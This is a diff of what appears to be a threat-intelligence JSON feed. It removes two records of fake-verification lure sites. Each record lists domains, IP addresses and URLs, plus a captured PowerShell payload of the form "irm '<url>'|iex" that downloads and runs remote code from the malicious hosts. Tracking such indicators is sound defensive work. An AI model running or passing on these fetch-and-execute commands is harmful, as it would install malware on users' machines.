@@ -9036,50 +9036,5 @@
     ],
     "ReportId": "cmx0wrmpn02tq0omlkbl6ydul",
     "ScannedAt": "2026-11-28T21:14:23.838000+00:00"
-  },
-  {
-    "UrlDomain": "waveintaiwan.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "50.87.172.179"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/8a9b3e727c9a4d36",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29931646",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/8a9b3e727c9a4d36'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/8a9b3e727c9a4d36"
-    ],
-    "ReportId": "cmx0vxin502ke0omlb7qt4b43",
-    "ScannedAt": "2026-11-28T20:50:58.917000+00:00"
-  },
-  {
-    "UrlDomain": "meetmed-financenavigator.org",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/b2894c9543046b52"
-    ],
-    "IP": [
-      "160.153.0.30"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/b2894c9543046b52')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/b2894c9543046b52"
-    ],
-    "ReportId": "cmx0vgm2l02d70oml0ryzf356",
-    "ScannedAt": "2026-11-28T20:37:50.065000+00:00"
   }
 ]
